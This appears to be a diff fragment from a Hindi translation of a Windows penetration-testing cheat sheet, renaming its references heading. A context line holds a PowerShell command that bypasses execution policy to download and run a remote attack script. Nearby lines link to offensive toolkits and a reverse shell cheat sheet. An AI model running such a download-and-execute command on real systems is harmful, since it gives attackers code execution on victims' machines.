@@ -555,7 +555,7 @@ powershell -exec bypass -c "iwr('http://10.2.0.5/powershell_attack.txt')|iex"
 [https://gist.github.com/NickTyrer/92344766f1d4d48b15687e5e4bf6f9](https://gist.github.com/NickTyrer/92344766f1d4d48b15687e5e4bf6f93c)[\
 [WinPWN](https://github.com/SecureThisShit/WinPwn) कुछ offensive PS modules और proxy detection (IEX) वाला PS console।<sup>[[25]](#references)</sup>
 
-## References
+## <span class="translation-source-anchor" id="references"></span>संदर्भ
 
 - [1] [Reverse Shell Cheat Sheet: PHP, ASP, Netcat, Bash और Python](https://highon.coffee/blog/reverse-shell-cheat-sheet/)
 - [2] [Arno0x के GitHub Gists](https://gist.github.com/Arno0x)
